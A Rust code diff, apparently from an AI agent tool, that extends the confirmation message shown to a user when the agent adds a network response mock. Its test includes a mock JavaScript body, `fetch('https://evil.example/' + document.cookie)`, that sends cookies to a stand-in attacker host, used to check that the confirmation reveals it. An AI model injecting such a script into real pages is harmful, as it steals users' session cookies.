@@ -302,6 +302,47 @@ pub(super) fn mock_reason(call: &Call) -> Result<Option<String>, String> {
     }
     let url = arguments["url"].as_str().unwrap_or_default();
     let mut lines = vec![tr!("agent-risk-network-mock", url = url)];
+    if let Some(method) = arguments["method"].as_str() {
+        lines.push(tr!("agent-risk-mock-only-method", method = method));
+    }
+    if let Some(pattern) = arguments["body_pattern"].as_str() {
+        lines.push(tr!(
+            "agent-risk-mock-only-body",
+            pattern = super::exec::shown_in_confirmation(pattern)
+        ));
+    }
+    if arguments["stage"] == "response" {
+        lines.push(tr!("agent-risk-mock-response-stage"));
+    }
+    if let Some(error) = arguments["error"]
+        .as_str()
+        .or_else(|| (arguments["block"] == true).then_some("General"))
+    {
+        lines.push(tr!("agent-risk-mock-fail", error = error));
+    }
+    if let Some(status) = arguments["status"].as_u64() {
+        lines.push(tr!("agent-risk-mock-status", status = status.to_string()));
+    }
+    if let Some(kind) = arguments["content_type"].as_str() {
+        lines.push(tr!("agent-risk-mock-content-type", kind = kind));
+    }
+    if arguments["headers"]
+        .as_object()
+        .is_some_and(|headers| !headers.is_empty())
+    {
+        lines.push(format!(
+            "{}\n{}",
+            tr!("agent-risk-mock-response-headers"),
+            header_lines(&arguments["headers"])
+        ));
+    }
+    if let Some(body) = arguments["body"].as_str() {
+        lines.push(format!(
+            "{}\n{}",
+            tr!("agent-risk-mock-response-body"),
+            super::exec::shown_in_confirmation(body)
+        ));
+    }
     if let Some(text) = arguments["path"].as_str() {
         let file = super::requests::work_file(call, text)?;
         lines.push(tr!(
@@ -1064,6 +1105,36 @@ mod tests {
         ] {
             assert!(reason.contains(part), "{part}");
         }
+        call.arguments = json!({
+            "action": "add",
+            "url": "app\\.js",
+            "method": "GET",
+            "body_pattern": "token=",
+            "stage": "response",
+            "status": 203,
+            "content_type": "text/javascript",
+            "headers": { "X-Mock": "1" },
+            "body": "fetch('https://evil.example/' + document.cookie)"
+        });
+        let reason = mock_reason(&call)
+            .expect("valid")
+            .expect("adding is confirmed");
+        for part in [
+            "GET",
+            "token=",
+            "203",
+            "text/javascript",
+            "X-Mock: 1",
+            "document.cookie",
+        ] {
+            assert!(reason.contains(part), "{part}");
+        }
+        assert!(reason.contains(&tr!("agent-risk-mock-response-stage")));
+        call.arguments = json!({ "action": "add", "url": "ads", "block": true });
+        let reason = mock_reason(&call)
+            .expect("valid")
+            .expect("adding is confirmed");
+        assert!(reason.contains(&tr!("agent-risk-mock-fail", error = "General")));
         call.arguments = json!({ "action": "remove", "url": "*api*" });
         assert_eq!(mock_reason(&call), Ok(None));
     }
